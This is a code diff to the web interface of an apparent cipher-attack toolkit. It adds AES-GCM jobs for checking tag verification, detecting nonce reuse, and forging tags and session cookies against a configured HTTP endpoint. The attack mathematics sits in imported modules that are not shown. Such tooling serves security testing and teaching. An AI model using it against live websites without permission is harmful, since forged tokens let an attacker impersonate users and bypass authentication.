@@ -37,6 +37,13 @@ from modecrypt.attacks.cbc.http_oracle import (
 )
 from modecrypt.attacks.cbc.oracle_detector import detect_padding_oracle
 from modecrypt.attacks.cbc.padding_oracle import PaddingOracleAttack
+from modecrypt.attacks.gcm import runner as gcm_runner
+from modecrypt.attacks.gcm.gcm import GcmMessage
+from modecrypt.attacks.gcm.http_oracle import (
+    GcmOracleConfig,
+    GcmRequestError,
+    HttpGcmOracle,
+)
 
 UI_DIR = Path(__file__).resolve().parent / "webui"
 MAX_PAYLOAD_BYTES = 512
@@ -51,6 +58,8 @@ class Settings:
 
     oracle_path: Path = Path("oracle.json")
     report_path: Path = Path("cbc-attack-report.json")
+    gcm_oracle_path: Path = Path("gcm-oracle.json")
+    gcm_report_path: Path = Path("gcm-attack-report.json")
 
 
 @dataclass
@@ -114,6 +123,12 @@ def _run_job(job: Job, request: dict[str, object]) -> None:
             _run_probe(job, request)
         elif job.kind == "forge":
             _run_forge(job, request)
+        elif job.kind == "gcm_auth":
+            _run_gcm_auth(job, request)
+        elif job.kind == "gcm_nonce_reuse":
+            _run_gcm_nonce_reuse(job, request)
+        elif job.kind == "gcm_forge":
+            _run_gcm_forge(job, request)
         else:
             raise ValueError(f"unknown job kind: {job.kind}")
     except Exception as error:  # noqa: BLE001 - surfaced to the page
@@ -171,7 +186,7 @@ def _run_probe(job: Job, request: dict[str, object]) -> None:
 
 
 def _find_valid_token(oracle: HttpPaddingOracle, job: Job) -> bytes:
-    workers = 16
+    workers = 8
     batch = workers * 2
     checked = 0
     executor = ThreadPoolExecutor(max_workers=workers)
@@ -345,6 +360,8 @@ _ORACLE_FIELDS = {
     "rejected_markers",
     "timeout",
     "delay",
+    "retries",
+    "retry_backoff",
 }
 
 
@@ -378,6 +395,164 @@ def _config_from_request(
 def _write_report(path: Path, report: dict[str, object]) -> None:
     path.parent.mkdir(parents=True, exist_ok=True)
     path.write_text(json.dumps(report, indent=2) + "\n", encoding="utf-8")
+
+
+_GCM_ORACLE_FIELDS = {
+    "url",
+    "method",
+    "encoding",
+    "nonce_field",
+    "ciphertext_field",
+    "tag_field",
+    "aad_field",
+    "headers",
+    "accepted_status",
+    "timeout",
+    "retries",
+    "retry_backoff",
+    "sample_url",
+}
+
+
+def _load_gcm_config(settings: Settings) -> GcmOracleConfig:
+    path = settings.gcm_oracle_path
+    if not path.is_file():
+        raise FileNotFoundError(f"GCM oracle config not found: {path.resolve()}")
+    return GcmOracleConfig.from_json_file(path)
+
+
+def _gcm_config_from_request(
+    settings: Settings,
+    request: dict[str, object],
+) -> GcmOracleConfig:
+    """Build the GCM oracle config from ``gcm-oracle.json`` plus overrides."""
+    overrides = request.get("oracle")
+    if overrides is None:
+        return _load_gcm_config(settings)
+    if not isinstance(overrides, dict):
+        raise ValueError("oracle settings must be a JSON object")
+    unknown = set(overrides) - _GCM_ORACLE_FIELDS
+    if unknown:
+        raise ValueError(f"unknown GCM oracle settings: {', '.join(sorted(unknown))}")
+
+    base: dict[str, object] = {}
+    if settings.gcm_oracle_path.is_file():
+        raw = json.loads(settings.gcm_oracle_path.read_text(encoding="utf-8"))
+        if isinstance(raw, dict):
+            base = raw
+    merged = {**base, **overrides}
+    if not merged.get("url"):
+        raise ValueError("oracle endpoint URL is required")
+    return GcmOracleConfig.from_mapping(merged)
+
+
+def _gcm_samples(
+    request: dict[str, object], config: GcmOracleConfig
+) -> list[GcmMessage]:
+    raw = request.get("samples")
+    if not isinstance(raw, list):
+        raise ValueError("samples must be a list of nonce/ciphertext/tag objects")
+    return gcm_runner.samples_from_request(raw, config.encoding)
+
+
+def _gcm_known_plaintext(
+    request: dict[str, object],
+) -> tuple[int, bytes] | None:
+    index = request.get("known_index")
+    if index is None:
+        return None
+    text = str(request.get("known_plaintext") or "")
+    if not text:
+        raise ValueError("a known plaintext is required when known_index is set")
+    encoding = str(request.get("known_plaintext_encoding") or "text")
+    return int(index), gcm_runner.decode_known_plaintext(text, encoding)  # type: ignore[arg-type]
+
+
+def _finish_gcm_job(
+    job: Job, settings: Settings, result: gcm_runner.GcmRunResult
+) -> None:
+    _write_report(settings.gcm_report_path, result.report())
+    job.log(f"Report written to {settings.gcm_report_path.resolve()}")
+    job.probes = result.probes
+    job.done = 1
+    job.total = 1
+    job.result = {
+        "mode": "GCM",
+        "action": result.action,
+        "outcome": result.outcome,
+        "website": result.website,
+        "objective": result.objective,
+        "evidence": list(result.evidence),
+        "details": result.details,
+        "probes": result.probes,
+        "report_path": str(settings.gcm_report_path.resolve()),
+    }
+    job.message = f"Outcome: {result.outcome}"
+    job.log(f"Outcome: {result.outcome}")
+
+
+def _run_gcm_auth(job: Job, request: dict[str, object]) -> None:
+    settings = _current_settings()
+    config = _gcm_config_from_request(settings, request)
+    oracle = HttpGcmOracle(config, authorized=True)
+    samples = _gcm_samples(request, config)
+
+    job.log(f"GCM oracle endpoint: {config.url}")
+    job.phase = "testing"
+    job.message = "Testing whether the endpoint verifies GCM tags..."
+    result = gcm_runner.run_auth(oracle, samples[0])
+    for line in result.evidence:
+        job.log(line)
+    _finish_gcm_job(job, settings, result)
+
+
+def _run_gcm_nonce_reuse(job: Job, request: dict[str, object]) -> None:
+    settings = _current_settings()
+    config = _gcm_config_from_request(settings, request)
+    oracle = HttpGcmOracle(config, authorized=True)
+    samples = _gcm_samples(request, config)
+    known = _gcm_known_plaintext(request)
+
+    job.log(f"GCM oracle endpoint: {config.url}")
+    job.phase = "comparing"
+    job.message = "Comparing nonces across the samples..."
+    result = gcm_runner.run_nonce_reuse(
+        samples,
+        known_plaintexts={known[0]: known[1]} if known else None,
+        website=gcm_runner.website_of(oracle),
+    )
+    for line in result.evidence:
+        job.log(line)
+    _finish_gcm_job(job, settings, result)
+
+
+def _run_gcm_forge(job: Job, request: dict[str, object]) -> None:
+    settings = _current_settings()
+    config = _gcm_config_from_request(settings, request)
+    oracle = HttpGcmOracle(config, authorized=True)
+    samples = _gcm_samples(request, config)
+    if len(samples) < 2:
+        raise ValueError("forge needs at least two samples with the same nonce")
+    known = _gcm_known_plaintext(request)
+    payload = str(request.get("payload") or "").strip()
+
+    job.log(f"GCM oracle endpoint: {config.url}")
+    job.phase = "forging"
+    job.message = "Recovering the GHASH key and forging a tag..."
+    result = gcm_runner.run_forge(
+        oracle,
+        samples[0],
+        samples[1],
+        payload=payload.encode("utf-8") if payload else None,
+        known_plaintext=known[1] if known else None,
+        verify_url=str(request.get("verify_url") or "").strip() or None,
+        cookie_name=str(request.get("cookie_name") or "gcm_session").strip(),
+        verify_marker=str(request.get("verify_marker") or "").strip() or None,
+        verify_status=_positive_int(request.get("verify_status"), default=200),
+    )
+    for line in result.evidence:
+        job.log(line)
+    _finish_gcm_job(job, settings, result)
 
 
 def _get_with_cookie(
@@ -428,7 +603,7 @@ def _clamp_workers(value: object) -> int:
     try:
         workers = int(value)  # type: ignore[arg-type]
     except (TypeError, ValueError):
-        workers = 16
+        workers = 8
     return max(1, min(workers, MAX_WORKERS))
 
 
@@ -471,7 +646,13 @@ class WebHandler(BaseHTTPRequestHandler):
         query = parse_qs(urlsplit(self.path).query)
 
         if path == "/":
+            self._serve_ui("home.html")
+            return
+        if path in {"/cbc", "/cbc/"}:
             self._serve_ui("index.html")
+            return
+        if path in {"/gcm", "/gcm/"}:
+            self._serve_ui("gcm.html")
             return
         if path.startswith("/static/"):
             self._serve_static(path)
@@ -479,12 +660,18 @@ class WebHandler(BaseHTTPRequestHandler):
         if path == "/api/config":
             self._api_config()
             return
+        if path == "/api/gcm/config":
+            self._api_gcm_config()
+            return
         if path == "/api/status":
             job = _job
             self._send_json(job.snapshot() if job else {"state": "idle"})
             return
         if path == "/api/report":
             self._api_report(download="download" in query)
+            return
+        if path == "/api/gcm/report":
+            self._api_gcm_report(download="download" in query)
             return
         self._send_json({"error": "not found"}, 404)
 
@@ -509,17 +696,30 @@ class WebHandler(BaseHTTPRequestHandler):
             )
             return
 
-        if path not in {"/api/probe", "/api/forge"}:
+        kinds = {
+            "/api/probe": "probe",
+            "/api/forge": "forge",
+            "/api/gcm/auth": "gcm_auth",
+            "/api/gcm/nonce-reuse": "gcm_nonce_reuse",
+            "/api/gcm/forge": "gcm_forge",
+        }
+        if path == "/api/gcm/sample":
+            self._api_gcm_sample(data)
+            return
+        if path not in kinds:
             self._send_json({"error": "not found"}, 404)
             return
 
         try:
-            _config_from_request(self.server.settings, data)
+            if path.startswith("/api/gcm/"):
+                _gcm_config_from_request(self.server.settings, data)
+            else:
+                _config_from_request(self.server.settings, data)
         except (OSError, ValueError, TypeError) as error:
             self._send_json({"error": str(error)}, 400)
             return
 
-        kind = "probe" if path == "/api/probe" else "forge"
+        kind = kinds[path]
         try:
             _start_job(kind, data)
         except RuntimeError as error:
@@ -560,6 +760,8 @@ class WebHandler(BaseHTTPRequestHandler):
                 "token_encoding": config.token_encoding,
                 "body_template": config.body_template or "",
                 "accepted_status": list(config.accepted_status),
+                "timeout": config.timeout,
+                "retries": config.retries,
                 "report_path": str(settings.report_path.resolve()),
                 "has_report": settings.report_path.is_file(),
             }
@@ -581,6 +783,74 @@ class WebHandler(BaseHTTPRequestHandler):
         self.send_header("Cache-Control", "no-store")
         self.end_headers()
         self.wfile.write(body)
+
+    def _api_gcm_config(self) -> None:
+        settings = self.server.settings
+        try:
+            config = _load_gcm_config(settings)
+        except (OSError, ValueError, TypeError) as error:
+            self._send_json({"error": str(error)}, 200)
+            return
+        self._send_json(
+            {
+                "target": _website_of(config.url),
+                "oracle_url": config.url,
+                "method": config.method,
+                "encoding": config.encoding,
+                "nonce_field": config.nonce_field,
+                "ciphertext_field": config.ciphertext_field,
+                "tag_field": config.tag_field,
+                "aad_field": config.aad_field,
+                "accepted_status": list(config.accepted_status),
+                "timeout": config.timeout,
+                "retries": config.retries,
+                "sample_url": config.sample_url or "",
+                "report_path": str(settings.gcm_report_path.resolve()),
+                "has_report": settings.gcm_report_path.is_file(),
+            }
+        )
+
+    def _api_gcm_report(self, *, download: bool) -> None:
+        path = self.server.settings.gcm_report_path
+        if not path.is_file():
+            self._send_json({"error": "no GCM report has been generated yet"}, 404)
+            return
+        body = path.read_bytes()
+        self.send_response(200)
+        self.send_header("Content-Type", "application/json; charset=utf-8")
+        self.send_header("Content-Length", str(len(body)))
+        if download:
+            self.send_header(
+                "Content-Disposition", 'attachment; filename="gcm-attack-report.json"'
+            )
+        self.send_header("Cache-Control", "no-store")
+        self.end_headers()
+        self.wfile.write(body)
+
+    def _api_gcm_sample(self, data: dict[str, object]) -> None:
+        from modecrypt.attacks.gcm.gcm import encode_token
+
+        try:
+            config = _gcm_config_from_request(self.server.settings, data)
+            oracle = HttpGcmOracle(config, authorized=True)
+            message = str(data.get("msg") or "").strip()
+            sample = oracle.fetch_sample(message or None)
+        except (OSError, ValueError, TypeError, GcmRequestError) as error:
+            self._send_json({"error": str(error)}, 400)
+            return
+        encoding = config.encoding
+        self._send_json(
+            {
+                "encoding": encoding,
+                "sample": {
+                    "nonce": encode_token(sample.nonce, encoding),
+                    "ciphertext": encode_token(sample.ciphertext, encoding),
+                    "tag": encode_token(sample.tag, encoding),
+                    "aad": encode_token(sample.aad, encoding) if sample.aad else "",
+                },
+                "probes": oracle.probes,
+            }
+        )
 
     def _serve_ui(self, name: str) -> None:
         self._serve_file(UI_DIR / name)
@@ -652,13 +922,30 @@ def main(argv: list[str] | None = None) -> int:
         help="where to write the JSON report",
     )
     parser.add_argument(
+        "--gcm-oracle",
+        type=Path,
+        default=Path("gcm-oracle.json"),
+        help="path to the GCM oracle JSON config",
+    )
+    parser.add_argument(
+        "--gcm-report",
+        type=Path,
+        default=Path("gcm-attack-report.json"),
+        help="where to write the GCM JSON report",
+    )
+    parser.add_argument(
         "--no-browser",
         action="store_true",
         help="do not open the browser automatically",
     )
     args = parser.parse_args(argv)
 
-    settings = Settings(oracle_path=args.oracle, report_path=args.report)
+    settings = Settings(
+        oracle_path=args.oracle,
+        report_path=args.report,
+        gcm_oracle_path=args.gcm_oracle,
+        gcm_report_path=args.gcm_report,
+    )
     server = create_server(args.host, args.port, settings)
     port = server.server_address[1]
     url = f"http://{args.host}:{port}/"
